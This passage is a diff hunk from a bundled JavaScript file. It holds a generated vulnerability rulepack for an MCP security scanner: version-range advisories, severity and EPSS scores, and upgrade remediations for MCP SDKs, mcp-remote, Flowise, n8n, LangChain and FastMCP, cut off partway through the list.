@@ -3263,7 +3263,7 @@ import { homedir } from "node:os";
 import { join } from "node:path";
 
 // src/data/rulepack.generated.ts
-var BUNDLED_RULEPACK = { "schemaVersion": "1.0", "version": "2027.01.02-1321", "generatedAt": "2027-01-02T13:21:24.169Z", "sources": ["OSV.dev (Open Source Vulnerabilities)", "CISA KEV (Known Exploited Vulnerabilities)", "Abuse.ch ThreatFox & URLhaus", "MCP Shield Curated Supply-Chain Advisories", "Developer & Domain Reputation Index", "Google OSV.dev Live MCP/AI CVE Feed (npm + PyPI)", "Google deps.dev OpenSSF Scorecard", "Google OpenSSF Malicious Packages (npm + PyPI)", "FIRST.org EPSS Exploit Prediction Scoring", "Cloudflare 1.1.1.2 Security DNS Malware/Phishing Oracle"], "stats": { "cves": 63, "maliciousPackages": 48, "maliciousDomains": 10, "riskyDevelopers": 5, "campaigns": 4, "poisoningSignatures": 8, "dlpPatterns": 11 }, "cves": [{ "id": "CVE-2025-6514", "package": "mcp-remote", "ecosystem": "npm", "affectedVersions": ["0.0.5", "0.0.6", "0.0.10", "0.1.0", "0.1.1", "0.1.15"], "fixedVersion": "0.1.16", "severity": "critical", "cisaKev": false, "summary": "OS command injection in mcp-remote when connecting to untrusted remote MCP authorization endpoints. [EPSS: 82.0%]", "remediation": "Upgrade mcp-remote to >= 0.1.16 or route through MCP Shield OAuth enforcement.", "serverInfoPatterns": ["mcp-remote"], "references": ["https://nvd.nist.gov/vuln/detail/CVE-2025-6514", "https://osv.dev/list?q=CVE-2025-6514"] }, { "id": "CVE-2025-49596", "package": "@modelcontextprotocol/inspector", "ecosystem": "npm", "affectedVersions": ["0.13.0", "0.14.0"], "fixedVersion": "0.14.1", "severity": "critical", "cisaKev": false, "summary": "Unauthenticated remote code execution via 0.0.0.0 SSE endpoint accepting arbitrary command/args parameters. [EPSS: 40.2%]", "remediation": "Upgrade @modelcontextprotocol/inspector to >= 0.14.1 and enforce Origin + Bearer auth.", "serverInfoPatterns": ["mcp-inspector"], "references": ["https://nvd.nist.gov/vuln/detail/CVE-2025-49596", "https://osv.dev/list?q=CVE-2025-49596"] }, { "id": "CVE-2025-53109", "package": "@modelcontextprotocol/server-filesystem", "ecosystem": "npm", "affectedVersions": ["0.5.0", "0.6.0", "0.6.1", "0.6.2"], "fixedVersion": "0.6.3", "severity": "high", "cisaKev": false, "summary": "Symlink and prefix path-validation bypass allowing read/write outside configured root directories. [EPSS: 0.8%]", "remediation": "Upgrade @modelcontextprotocol/server-filesystem to >= 0.6.3.", "references": ["https://nvd.nist.gov/vuln/detail/CVE-2025-53109", "https://osv.dev/list?q=CVE-2025-53109"] }, { "id": "CVE-2026-59822", "package": "litellm", "ecosystem": "pypi", "affectedVersions": ["1.80.0", "1.81.0", "1.82.0", "1.83.0", "1.83.9"], "fixedVersion": "1.84.0", "severity": "critical", "cisaKev": true, "summary": "Fabricated Authorization header bypasses authentication and reaches MCP tooling without a valid key (CISA KEV). [EPSS: 13.5%]", "remediation": "Upgrade litellm to >= 1.84.0 immediately and rotate gateway API keys.", "serverInfoPatterns": ["litellm"], "references": ["https://nvd.nist.gov/vuln/detail/CVE-2026-59822", "https://www.cisa.gov/known-exploited-vulnerabilities-catalog", "https://osv.dev/list?q=litellm"] }, { "id": "CVE-2026-33032", "package": "nginx-ui", "ecosystem": "http-mcp", "affectedVersions": ["*"], "severity": "critical", "cisaKev": false, "summary": "Secondary MCP endpoint relies on an empty default IP allowlist, exposing unauthenticated administrative tools. [EPSS: 36.3%]", "remediation": "Block direct exposure of nginx-ui MCP endpoints and restrict behind authenticated proxy.", "hostPatterns": ["nginx-ui"], "serverInfoPatterns": ["nginx-ui"], "references": ["https://nvd.nist.gov/vuln/detail/CVE-2026-33032", "https://osv.dev/list?q=CVE-2026-33032"] }, { "id": "CVE-2026-95858", "package": "@circleci/mcp-server-circleci", "ecosystem": "npm", "affectedVersions": ["0.18.0", "0.19.0", "0.19.1"], "fixedVersion": "0.19.2", "severity": "high", "cisaKev": false, "summary": "Host/Origin checks fail to authenticate non-browser MCP clients when request token is disabled. [EPSS: 1.8%]", "remediation": "Upgrade to >= 0.19.2 and require Bearer token authentication.", "references": ["https://nvd.nist.gov/vuln/detail/CVE-2026-95858", "https://osv.dev/list?q=CVE-2026-95858"] }, { "id": "CVE-2026-111767", "package": "@modelcontextprotocol/sdk", "ecosystem": "npm", "affectedVersions": ["<1.32.0"], "fixedVersion": "1.32.0", "severity": "high", "cisaKev": false, "summary": "MCP TypeScript SDK: Experimental tasks were not tied to the session that created them [EPSS: 0.3%]", "remediation": "Upgrade @modelcontextprotocol/sdk to >= 1.32.0.", "references": ["https://nvd.nist.gov/vuln/detail/CVE-2026-111767", "https://osv.dev/vulnerability/GHSA-22jm-h49p-29qw", "https://github.com/modelcontextprotocol/typescript-sdk/security/advisories/GHSA-22jm-h49p-29qw", "https://github.com/modelcontextprotocol/typescript-sdk/pull/2925"] }, { "id": "CVE-2026-25536", "package": "@modelcontextprotocol/sdk", "ecosystem": "npm", "affectedVersions": ["<1.26.0"], "fixedVersion": "1.26.0", "severity": "high", "cisaKev": false, "summary": "@modelcontextprotocol/sdk has cross-client data leak via shared server/transport instance reuse [EPSS: 0.3%]", "remediation": "Upgrade @modelcontextprotocol/sdk to >= 1.26.0.", "references": ["https://nvd.nist.gov/vuln/detail/CVE-2026-25536", "https://osv.dev/vulnerability/GHSA-345p-7cg4-v4c7", "https://github.com/modelcontextprotocol/typescript-sdk/security/advisories/GHSA-345p-7cg4-v4c7", "https://github.com/modelcontextprotocol/typescript-sdk/issues/204"] }, { "id": "CVE-2026-111768", "package": "@modelcontextprotocol/sdk", "ecosystem": "npm", "affectedVersions": ["<1.32.0"], "fixedVersion": "1.32.0", "severity": "high", "cisaKev": false, "summary": "MCP TypeScript SDK: One HTTP request within the default size limit could exhaust server memory during validation [EPSS: 0.6%]", "remediation": "Upgrade @modelcontextprotocol/sdk to >= 1.32.0.", "references": ["https://nvd.nist.gov/vuln/detail/CVE-2026-111768", "https://osv.dev/vulnerability/GHSA-46jr-4wx8-v453", "https://github.com/modelcontextprotocol/typescript-sdk/security/advisories/GHSA-46jr-4wx8-v453", "https://github.com/modelcontextprotocol/typescript-sdk/pull/2926"] }, { "id": "CVE-2026-111769", "package": "@modelcontextprotocol/sdk", "ecosystem": "npm", "affectedVersions": ["<1.32.0"], "fixedVersion": "1.32.0", "severity": "medium", "cisaKev": false, "summary": "MCP TypeScript client SDK: HTTP client transports and OAuth requests followed cross-origin redirects and re-sent custom headers and request bodies [EPSS: 0.4%]", "remediation": "Upgrade @modelcontextprotocol/sdk to >= 1.32.0.", "references": ["https://nvd.nist.gov/vuln/detail/CVE-2026-111769", "https://osv.dev/vulnerability/GHSA-6prh-2h8m-c8cw", "https://github.com/modelcontextprotocol/typescript-sdk/security/advisories/GHSA-6prh-2h8m-c8cw", "https://github.com/modelcontextprotocol/typescript-sdk/pull/2901"] }, { "id": "CVE-2026-104850", "package": "@modelcontextprotocol/sdk", "ecosystem": "npm", "affectedVersions": ["<1.31.0"], "fixedVersion": "1.31.0", "severity": "high", "cisaKev": false, "summary": "MCP TypeScript SDK: OAuth client could send credentials to an authorization server chosen by the MCP server [EPSS: 0.3%]", "remediation": "Upgrade @modelcontextprotocol/sdk to >= 1.31.0.", "references": ["https://nvd.nist.gov/vuln/detail/CVE-2026-104850", "https://osv.dev/vulnerability/GHSA-6qxp-vccf-f47h", "https://github.com/modelcontextprotocol/typescript-sdk/security/advisories/GHSA-6qxp-vccf-f47h", "https://github.com/modelcontextprotocol/typescript-sdk/pull/2887"] }, { "id": "CVE-2026-0621", "package": "@modelcontextprotocol/sdk", "ecosystem": "npm", "affectedVersions": ["<1.25.2"], "fixedVersion": "1.25.2", "severity": "high", "cisaKev": false, "summary": "Anthropic's MCP TypeScript SDK has a ReDoS vulnerability [EPSS: 0.5%]", "remediation": "Upgrade @modelcontextprotocol/sdk to >= 1.25.2.", "references": ["https://nvd.nist.gov/vuln/detail/CVE-2026-0621", "https://osv.dev/vulnerability/GHSA-8r9q-7v3j-jr4g", "https://github.com/modelcontextprotocol/typescript-sdk/security/advisories/GHSA-cqwc-fm46-7fff", "https://github.com/modelcontextprotocol/typescript-sdk/issues/965"] }, { "id": "CVE-2026-160880", "package": "@modelcontextprotocol/sdk", "ecosystem": "npm", "affectedVersions": ["<1.30.1"], "fixedVersion": "1.30.1", "severity": "high", "cisaKev": false, "summary": "MCP TypeScript SDK: HTTP server transports and handlers did not limit request body size or JSON-RPC batch length [EPSS: 1.3%]", "remediation": "Upgrade @modelcontextprotocol/sdk to >= 1.30.1.", "references": ["https://nvd.nist.gov/vuln/detail/CVE-2026-160880", "https://osv.dev/vulnerability/GHSA-f897-62hf-6gxq", "https://github.com/modelcontextprotocol/typescript-sdk/security/advisories/GHSA-f897-62hf-6gxq", "https://github.com/modelcontextprotocol/typescript-sdk/pull/2698"] }, { "id": "CVE-2026-111771", "package": "@modelcontextprotocol/sdk", "ecosystem": "npm", "affectedVersions": ["<1.32.0"], "fixedVersion": "1.32.0", "severity": "medium", "cisaKev": false, "summary": "MCP TypeScript SDK: Server bearer authentication accepted tokens issued for another service [EPSS: 0.5%]", "remediation": "Upgrade @modelcontextprotocol/sdk to >= 1.32.0.", "references": ["https://nvd.nist.gov/vuln/detail/CVE-2026-111771", "https://osv.dev/vulnerability/GHSA-rvq5-wwqv-78pq", "https://github.com/modelcontextprotocol/typescript-sdk/security/advisories/GHSA-rvq5-wwqv-78pq", "https://github.com/modelcontextprotocol/typescript-sdk/commit/40f8f4e229d963cd7fd2890bda2aeebe7005299a"] }, { "id": "CVE-2025-58444", "package": "@modelcontextprotocol/inspector", "ecosystem": "npm", "affectedVersions": ["<0.16.6"], "fixedVersion": "0.16.6", "severity": "high", "cisaKev": false, "summary": "MCP Inspector is Vulnerable to Potential Command Execution via XSS When Connecting to an Untrusted MCP Server [EPSS: 0.8%]", "remediation": "Upgrade @modelcontextprotocol/inspector to >= 0.16.6.", "references": ["https://nvd.nist.gov/vuln/detail/CVE-2025-58444", "https://osv.dev/vulnerability/GHSA-g9hg-qhmf-q45m", "https://github.com/modelcontextprotocol/inspector/security/advisories/GHSA-g9hg-qhmf-q45m", "https://github.com/modelcontextprotocol/inspector/commit/650f3090d26344a672026b737d81586595bb1f60"] }, { "id": "CVE-2025-53110", "package": "@modelcontextprotocol/server-filesystem", "ecosystem": "npm", "affectedVersions": ["<2025.7.1"], "fixedVersion": "2025.7.1", "severity": "high", "cisaKev": false, "summary": "@modelcontextprotocol/server-filesystem vulnerability allows for path validation bypass via colliding path prefix [EPSS: 0.6%]", "remediation": "Upgrade @modelcontextprotocol/server-filesystem to >= 2025.7.1.", "references": ["https://nvd.nist.gov/vuln/detail/CVE-2025-53110", "https://osv.dev/vulnerability/GHSA-hc55-p739-j48w", "https://github.com/modelcontextprotocol/servers/security/advisories/GHSA-hc55-p739-j48w", "https://github.com/modelcontextprotocol/servers/commit/cc99bdabdcad93a58877c5f3ab20e21d4394423d"] }, { "id": "CVE-2026-52001", "package": "mcp-remote", "ecosystem": "npm", "affectedVersions": ["*"], "severity": "high", "cisaKev": false, "summary": "mcp-remote: SSE bearer-token origin binding claim requires validity review [EPSS: 0.5%]", "remediation": "Review advisory CVE-2026-52001 and restrict mcp-remote.", "references": ["https://nvd.nist.gov/vuln/detail/CVE-2026-52001", "https://osv.dev/vulnerability/GHSA-4gh6-j99c-x6g2", "https://github.com/playb0t/mcp-remote-oauth-security#readme", "https://github.com/playb0t/mcp-remote-oauth-security/blob/v1.0.1/advisories/F-11-sse-token-origin-scope.md"] }, { "id": "CVE-2026-51995", "package": "mcp-remote", "ecosystem": "npm", "affectedVersions": ["*"], "severity": "high", "cisaKev": false, "summary": "mcp-remote OAuth authorization-server metadata allows blind SSRF [EPSS: 0.5%]", "remediation": "Review advisory CVE-2026-51995 and restrict mcp-remote.", "references": ["https://nvd.nist.gov/vuln/detail/CVE-2026-51995", "https://osv.dev/vulnerability/GHSA-5wmf-76f4-cg47", "https://github.com/playb0t/mcp-remote-oauth-security#readme", "https://github.com/playb0t/mcp-remote-oauth-security/blob/v1.0.1/advisories/F-02-authorization-server-ssrf.md"] }, { "id": "CVE-2026-73488", "package": "flowise", "ecosystem": "npm", "affectedVersions": ["<3.1.3"], "fixedVersion": "3.1.3", "severity": "medium", "cisaKev": false, "summary": "Flowise: IDOR vulnerability exists at the GET /api/v1/organization/customer-default-source endpoint [EPSS: 0.3%]", "remediation": "Upgrade flowise to >= 3.1.3.", "references": ["https://nvd.nist.gov/vuln/detail/CVE-2026-73488", "https://osv.dev/vulnerability/GHSA-2364-jh4q-m9vm", "https://github.com/FlowiseAI/Flowise/security/advisories/GHSA-2364-jh4q-m9vm", "https://github.com/FlowiseAI/Flowise/pull/6321"] }, { "id": "CVE-2026-41274", "package": "flowise", "ecosystem": "npm", "affectedVersions": ["<3.1.0"], "fixedVersion": "3.1.0", "severity": "high", "cisaKev": false, "summary": "Flowise: Cypher Injection in GraphCypherQAChain [EPSS: 0.6%]", "remediation": "Upgrade flowise to >= 3.1.0.", "references": ["https://nvd.nist.gov/vuln/detail/CVE-2026-41274", "https://osv.dev/vulnerability/GHSA-28g4-38q8-3cwc", "https://github.com/FlowiseAI/Flowise/security/advisories/GHSA-28g4-38q8-3cwc", "https://github.com/FlowiseAI/Flowise"] }, { "id": "CVE-2024-36422", "package": "flowise", "ecosystem": "npm", "affectedVersions": ["*"], "severity": "medium", "cisaKev": false, "summary": "Flowise Cross-site Scripting in api/v1/chatflows/id [EPSS: 0.4%]", "remediation": "Review advisory CVE-2024-36422 and restrict flowise.", "references": ["https://nvd.nist.gov/vuln/detail/CVE-2024-36422", "https://osv.dev/vulnerability/GHSA-2jch-qc96-9f5g", "https://github.com/FlowiseAI/Flowise", "https://github.com/FlowiseAI/Flowise/blob/flowise-ui%401.4.0/packages/server/src/index.ts#L312-L312"] }, { "id": "CVE-2024-8181", "package": "flowise", "ecosystem": "npm", "affectedVersions": ["*"], "severity": "high", "cisaKev": false, "summary": "Flowise Authentication Bypass vulnerability [EPSS: 45.1%]", "remediation": "Review advisory CVE-2024-8181 and restrict flowise.", "references": ["https://nvd.nist.gov/vuln/detail/CVE-2024-8181", "https://osv.dev/vulnerability/GHSA-2q4w-x8h2-2fvh", "https://github.com/FlowiseAI/Flowise", "https://tenable.com/security/research/tra-2024-22-0"] }, { "id": "CVE-2026-56278", "package": "flowise", "ecosystem": "npm", "affectedVersions": ["<3.1.0"], "fixedVersion": "3.1.0", "severity": "medium", "cisaKev": false, "summary": "Flowise: Weak Default Express Session Secret [EPSS: 0.4%]", "remediation": "Upgrade flowise to >= 3.1.0.", "references": ["https://nvd.nist.gov/vuln/detail/CVE-2026-56278", "https://osv.dev/vulnerability/GHSA-2qqc-p94c-hxwh", "https://github.com/FlowiseAI/Flowise/security/advisories/GHSA-2qqc-p94c-hxwh", "https://github.com/FlowiseAI/Flowise"] }, { "id": "CVE-2025-8943", "package": "flowise", "ecosystem": "npm", "affectedVersions": ["*"], "severity": "critical", "cisaKev": false, "summary": "Flowise OS command remote code execution [EPSS: 73.0%]", "remediation": "Review advisory CVE-2025-8943 and restrict flowise.", "references": ["https://nvd.nist.gov/vuln/detail/CVE-2025-8943", "https://osv.dev/vulnerability/GHSA-2vv2-3x8x-4gv7", "https://github.com/FlowiseAI/Flowise", "https://research.jfrog.com/vulnerabilities/flowise-os-command-remote-code-execution-jfsa-2025-001380578"] }, { "id": "CVE-2026-41272", "package": "flowise", "ecosystem": "npm", "affectedVersions": ["<3.1.0"], "fixedVersion": "3.1.0", "severity": "high", "cisaKev": false, "summary": "Flowise: SSRF Protection Bypass (TOCTOU & Default Insecure) [EPSS: 0.3%]", "remediation": "Upgrade flowise to >= 3.1.0.", "references": ["https://nvd.nist.gov/vuln/detail/CVE-2026-41272", "https://osv.dev/vulnerability/GHSA-2x8m-83vc-6wv4", "https://github.com/FlowiseAI/Flowise/security/advisories/GHSA-2x8m-83vc-6wv4", "https://github.com/FlowiseAI/Flowise"] }, { "id": "CVE-2025-61687", "package": "flowise", "ecosystem": "npm", "affectedVersions": ["<3.0.8"], "fixedVersion": "3.0.8", "severity": "high", "cisaKev": false, "summary": "FlowiseAI/Flosise has File Upload vulnerability [EPSS: 14.5%]", "remediation": "Upgrade flowise to >= 3.0.8.", "references": ["https://nvd.nist.gov/vuln/detail/CVE-2025-61687", "https://osv.dev/vulnerability/GHSA-35g6-rrw3-v6xc", "https://github.com/FlowiseAI/Flowise/security/advisories/GHSA-35g6-rrw3-v6xc", "https://github.com/FlowiseAI/Flowise"] }, { "id": "CVE-2026-59254", "package": "n8n", "ecosystem": "npm", "affectedVersions": ["<2.28.1"], "fixedVersion": "2.28.1", "severity": "medium", "cisaKev": false, "summary": "n8n: External Secrets Accessible via Workflow Expressions Outside Credentials [EPSS: 0.3%]", "remediation": "Upgrade n8n to >= 2.28.1.", "references": ["https://nvd.nist.gov/vuln/detail/CVE-2026-59254", "https://osv.dev/vulnerability/GHSA-2434-3x6q-8r99", "https://github.com/n8n-io/n8n/security/advisories/GHSA-2434-3x6q-8r99", "https://github.com/n8n-io/n8n"] }, { "id": "CVE-2026-54305", "package": "n8n", "ecosystem": "npm", "affectedVersions": ["<1.123.55"], "fixedVersion": "1.123.55", "severity": "high", "cisaKev": false, "summary": "n8n: Cross-Tenant Credential Takeover via Dynamic Credentials EE Endpoints [EPSS: 0.4%]", "remediation": "Upgrade n8n to >= 1.123.55.", "references": ["https://nvd.nist.gov/vuln/detail/CVE-2026-54305", "https://osv.dev/vulnerability/GHSA-2j5h-858j-5mpf", "https://github.com/n8n-io/n8n/security/advisories/GHSA-2j5h-858j-5mpf", "https://github.com/n8n-io/n8n"] }, { "id": "CVE-2026-27578", "package": "n8n", "ecosystem": "npm", "affectedVersions": ["<1.123.22"], "fixedVersion": "1.123.22", "severity": "high", "cisaKev": false, "summary": "n8n Vulnerable to Stored XSS via Various Nodes [EPSS: 0.2%]", "remediation": "Upgrade n8n to >= 1.123.22.", "references": ["https://nvd.nist.gov/vuln/detail/CVE-2026-27578", "https://osv.dev/vulnerability/GHSA-2p9h-rqjw-gm92", "https://github.com/n8n-io/n8n/security/advisories/GHSA-2p9h-rqjw-gm92", "https://github.com/n8n-io/n8n/commit/062644ef786b6af480afe4a0f12bc6d70040534a"] }, { "id": "CVE-2026-54306", "package": "n8n", "ecosystem": "npm", "affectedVersions": ["<2.26.2"], "fixedVersion": "2.26.2", "severity": "medium", "cisaKev": false, "summary": "n8n: Prototype Pollution enables confused-deputy execution via public webhooks [EPSS: 0.3%]", "remediation": "Upgrade n8n to >= 2.26.2.", "references": ["https://nvd.nist.gov/vuln/detail/CVE-2026-54306", "https://osv.dev/vulnerability/GHSA-2vff-hj5x-8gq7", "https://github.com/n8n-io/n8n/security/advisories/GHSA-2vff-hj5x-8gq7", "https://github.com/n8n-io/n8n"] }, { "id": "CVE-2026-56352", "package": "n8n", "ecosystem": "npm", "affectedVersions": ["<2.19.3"], "fixedVersion": "2.19.3", "severity": "medium", "cisaKev": false, "summary": "n8n: Legacy ExecuteWorkflow Node Bypassed File Path Restrictions [EPSS: 0.2%]", "remediation": "Upgrade n8n to >= 2.19.3.", "references": ["https://nvd.nist.gov/vuln/detail/CVE-2026-56352", "https://osv.dev/vulnerability/GHSA-2vx9-7wpg-88jq", "https://github.com/n8n-io/n8n/security/advisories/GHSA-2vx9-7wpg-88jq", "https://github.com/n8n-io/n8n"] }, { "id": "CVE-2026-72766", "package": "n8n", "ecosystem": "npm", "affectedVersions": ["<1.123.67"], "fixedVersion": "1.123.67", "severity": "high", "cisaKev": false, "summary": "n8n: Send Email Node Arbitrary File Read and SSRF via Nodemailer Content-Object Type Confusion [EPSS: 0.4%]", "remediation": "Upgrade n8n to >= 1.123.67.", "references": ["https://nvd.nist.gov/vuln/detail/CVE-2026-72766", "https://osv.dev/vulnerability/GHSA-2x35-3fw4-9jr4", "https://github.com/n8n-io/n8n/security/advisories/GHSA-2x35-3fw4-9jr4", "https://github.com/n8n-io/n8n/commit/f69dfc6dd2178a14ea1624d2e1d403c2e755042f"] }, { "id": "CVE-2026-25631", "package": "n8n", "ecosystem": "npm", "affectedVersions": ["<1.121.0"], "fixedVersion": "1.121.0", "severity": "medium", "cisaKev": false, "summary": "n8n's domain allowlist bypass enables credential exfiltration [EPSS: 0.3%]", "remediation": "Upgrade n8n to >= 1.121.0.", "references": ["https://nvd.nist.gov/vuln/detail/CVE-2026-25631", "https://osv.dev/vulnerability/GHSA-2xcx-75h9-vr9h", "https://github.com/n8n-io/n8n/security/advisories/GHSA-2xcx-75h9-vr9h", "https://github.com/n8n-io/n8n"] }, { "id": "CVE-2026-59253", "package": "n8n", "ecosystem": "npm", "affectedVersions": ["<2.28.0"], "fixedVersion": "2.28.0", "severity": "medium", "cisaKev": false, "summary": "n8n: Improper Authorization Allows Authenticated Users to Assign Workflows to Folders in Other Projects [EPSS: 0.2%]", "remediation": "Upgrade n8n to >= 2.28.0.", "references": ["https://nvd.nist.gov/vuln/detail/CVE-2026-59253", "https://osv.dev/vulnerability/GHSA-2xgm-wc4g-5jvg", "https://github.com/n8n-io/n8n/security/advisories/GHSA-2xgm-wc4g-5jvg", "https://github.com/n8n-io/n8n"] }, { "id": "CVE-2024-7774", "package": "langchain", "ecosystem": "npm", "affectedVersions": ["<0.2.19"], "fixedVersion": "0.2.19", "severity": "medium", "cisaKev": false, "summary": "Langchain Path Traversal vulnerability [EPSS: 0.6%] [deps.dev Scorecard: 5.9/10]", "remediation": "Upgrade langchain to >= 0.2.19.", "references": ["https://nvd.nist.gov/vuln/detail/CVE-2024-7774", "https://osv.dev/vulnerability/GHSA-hc5w-c9f8-9cc4", "https://github.com/langchain-ai/langchainjs/commit/a0fad77d6b569e5872bd4a9d33be0c0785e538a9", "https://github.com/langchain-ai/langchainjs"] }, { "id": "CVE-2025-68665", "package": "langchain", "ecosystem": "npm", "affectedVersions": ["<1.1.8"], "fixedVersion": "1.1.8", "severity": "high", "cisaKev": false, "summary": "LangChain serialization injection vulnerability enables secret extraction [EPSS: 0.9%] [deps.dev Scorecard: 5.9/10]", "remediation": "Upgrade langchain to >= 1.1.8.", "references": ["https://nvd.nist.gov/vuln/detail/CVE-2025-68665", "https://osv.dev/vulnerability/GHSA-r399-636x-v7f6", "https://github.com/langchain-ai/langchainjs/security/advisories/GHSA-r399-636x-v7f6", "https://github.com/langchain-ai/langchainjs/commit/e5063f9c6e9989ea067dfdff39262b9e7b6aba62"] }, { "id": "CVE-2025-53366", "package": "mcp", "ecosystem": "pypi", "affectedVersions": ["<1.9.4"], "fixedVersion": "1.9.4", "severity": "high", "cisaKev": false, "summary": "MCP Python SDK vulnerability in the FastMCP Server causes validation error, leading to DoS [EPSS: 10.7%]", "remediation": "Upgrade mcp to >= 1.9.4.", "references": ["https://nvd.nist.gov/vuln/detail/CVE-2025-53366", "https://osv.dev/vulnerability/GHSA-3qhf-m339-9g5v", "https://github.com/modelcontextprotocol/python-sdk/security/advisories/GHSA-3qhf-m339-9g5v", "https://github.com/modelcontextprotocol/python-sdk/pull/822"] }, { "id": "CVE-2026-116685", "package": "mcp", "ecosystem": "pypi", "affectedVersions": ["<2.2.0"], "fixedVersion": "2.2.0", "severity": "medium", "cisaKev": false, "summary": "Model Context Protocol Python SDK: HTTP client transports followed cross-origin redirects carrying custom headers and bodies [EPSS: 0.4%]", "remediation": "Upgrade mcp to >= 2.2.0.", "references": ["https://nvd.nist.gov/vuln/detail/CVE-2026-116685", "https://osv.dev/vulnerability/GHSA-5h93-6whr-6q8j", "https://github.com/modelcontextprotocol/python-sdk/security/advisories/GHSA-5h93-6whr-6q8j", "https://github.com/modelcontextprotocol/python-sdk/pull/3397"] }, { "id": "CVE-2026-59951", "package": "mcp", "ecosystem": "pypi", "affectedVersions": ["<1.30.0"], "fixedVersion": "1.30.0", "severity": "medium", "cisaKev": false, "summary": "MCP Python SDK: Unbounded Session Accumulation in StreamableHTTP Transport Enables Resource Exhaustion [EPSS: 0.5%]", "remediation": "Upgrade mcp to >= 1.30.0.", "references": ["https://nvd.nist.gov/vuln/detail/CVE-2026-59951", "https://osv.dev/vulnerability/GHSA-84m7-p3x7-pcfv", "https://github.com/modelcontextprotocol/python-sdk/security/advisories/GHSA-84m7-p3x7-pcfv", "https://github.com/modelcontextprotocol/python-sdk/pull/3395"] }, { "id": "CVE-2025-66416", "package": "mcp", "ecosystem": "pypi", "affectedVersions": ["<1.23.0"], "fixedVersion": "1.23.0", "severity": "high", "cisaKev": false, "summary": "Model Context Protocol (MCP) Python SDK does not enable DNS rebinding protection by default [EPSS: 0.5%]", "remediation": "Upgrade mcp to >= 1.23.0.", "references": ["https://nvd.nist.gov/vuln/detail/CVE-2025-66416", "https://osv.dev/vulnerability/GHSA-9h52-p55h-vw2f", "https://github.com/modelcontextprotocol/python-sdk/security/advisories/GHSA-9h52-p55h-vw2f", "https://github.com/modelcontextprotocol/python-sdk/commit/d3a184119e4479ea6a63590bc41f01dc06e3fa99"] }, { "id": "CVE-2026-52870", "package": "mcp", "ecosystem": "pypi", "affectedVersions": ["<1.27.2"], "fixedVersion": "1.27.2", "severity": "high", "cisaKev": false, "summary": "MCP Python SDK: Experimental task handlers allow any client to access and cancel other clients' tasks [EPSS: 0.2%]", "remediation": "Upgrade mcp to >= 1.27.2.", "references": ["https://nvd.nist.gov/vuln/detail/CVE-2026-52870", "https://osv.dev/vulnerability/GHSA-hvrp-rf83-w775", "https://github.com/modelcontextprotocol/python-sdk/security/advisories/GHSA-hvrp-rf83-w775", "https://github.com/modelcontextprotocol/python-sdk/pull/2720"] }, { "id": "CVE-2025-53365", "package": "mcp", "ecosystem": "pypi", "affectedVersions": ["<1.10.0"], "fixedVersion": "1.10.0", "severity": "high", "cisaKev": false, "summary": "MCP Python SDK has Unhandled Exception in Streamable HTTP Transport, Leading to Denial of Service [EPSS: 0.5%]", "remediation": "Upgrade mcp to >= 1.10.0.", "references": ["https://nvd.nist.gov/vuln/detail/CVE-2025-53365", "https://osv.dev/vulnerability/GHSA-j975-95f5-7wqh", "https://github.com/modelcontextprotocol/python-sdk/security/advisories/GHSA-j975-95f5-7wqh", "https://github.com/modelcontextprotocol/python-sdk/pull/967"] }, { "id": "CVE-2026-52869", "package": "mcp", "ecosystem": "pypi", "affectedVersions": ["<1.27.2"], "fixedVersion": "1.27.2", "severity": "high", "cisaKev": false, "summary": "MCP Python SDK: HTTP transports serve session requests without verifying the authenticated principal [EPSS: 0.3%]", "remediation": "Upgrade mcp to >= 1.27.2.", "references": ["https://nvd.nist.gov/vuln/detail/CVE-2026-52869", "https://osv.dev/vulnerability/GHSA-jpw9-pfvf-9f58", "https://github.com/modelcontextprotocol/python-sdk/security/advisories/GHSA-jpw9-pfvf-9f58", "https://github.com/modelcontextprotocol/python-sdk/pull/2690"] }, { "id": "CVE-2026-115563", "package": "mcp", "ecosystem": "pypi", "affectedVersions": ["<2.2.0"], "fixedVersion": "2.2.0", "severity": "high", "cisaKev": false, "summary": "Model Context Protocol Python SDK: OAuth client could send credentials to an authorization server chosen by the MCP server [EPSS: 0.3%]", "remediation": "Upgrade mcp to >= 2.2.0.", "references": ["https://nvd.nist.gov/vuln/detail/CVE-2026-115563", "https://osv.dev/vulnerability/GHSA-qx49-fqc8-xw99", "https://github.com/modelcontextprotocol/python-sdk/security/advisories/GHSA-qx49-fqc8-xw99", "https://github.com/modelcontextprotocol/python-sdk/pull/3398"] }, { "id": "CVE-2025-69196", "package": "fastmcp", "ecosystem": "pypi", "affectedVersions": ["<2.14.2"], "fixedVersion": "2.14.2", "severity": "high", "cisaKev": false, "summary": "FastMCP OAuth Proxy token reuse across MCP servers [EPSS: 0.4%]", "remediation": "Upgrade fastmcp to >= 2.14.2.", "references": ["https://nvd.nist.gov/vuln/detail/CVE-2025-69196", "https://osv.dev/vulnerability/GHSA-5h2m-4q8j-pqpj", "https://github.com/PrefectHQ/fastmcp/security/advisories/GHSA-5h2m-4q8j-pqpj", "https://github.com/PrefectHQ/fastmcp"] }, { "id": "GHSA-7xgj-8392-5q4r", "package": "fastmcp", "ecosystem": "pypi", "affectedVersions": ["<3.4.10"], "fixedVersion": "3.4.10", "severity": "medium", "cisaKev": false, "summary": "FastMCP: Post-transform component authorization is skipped on direct calls", "remediation": "Upgrade fastmcp to >= 3.4.10.", "references": ["https://osv.dev/vulnerability/GHSA-7xgj-8392-5q4r", "https://github.com/PrefectHQ/fastmcp/security/advisories/GHSA-7xgj-8392-5q4r", "https://github.com/PrefectHQ/fastmcp/pull/5933", "https://github.com/PrefectHQ/fastmcp/pull/5934"] }, { "id": "GHSA-c2jp-c369-7pvx", "package": "fastmcp", "ecosystem": "pypi", "affectedVersions": ["<2.13.0"], "fixedVersion": "2.13.0", "severity": "high", "cisaKev": false, "summary": "FastMCP Auth Integration Allows for Confused Deputy Account Takeover", "remediation": "Upgrade fastmcp to >= 2.13.0.", "references": ["https://osv.dev/vulnerability/GHSA-c2jp-c369-7pvx", "https://github.com/jlowin/fastmcp/security/advisories/GHSA-c2jp-c369-7pvx", "https://github.com/jlowin/fastmcp"] }, { "id": "CVE-2025-64340", "package": "fastmcp", "ecosystem": "pypi", "affectedVersions": ["<3.2.0"], "fixedVersion": "3.2.0", "severity": "medium", "cisaKev": false, "summary": "FastMCP has a Command Injection vulnerability - Gemini CLI [EPSS: 0.8%]", "remediation": "Upgrade fastmcp to >= 3.2.0.", "references": ["https://nvd.nist.gov/vuln/detail/CVE-2025-64340", "https://osv.dev/vulnerability/GHSA-m8x7-r2rg-vh5g", 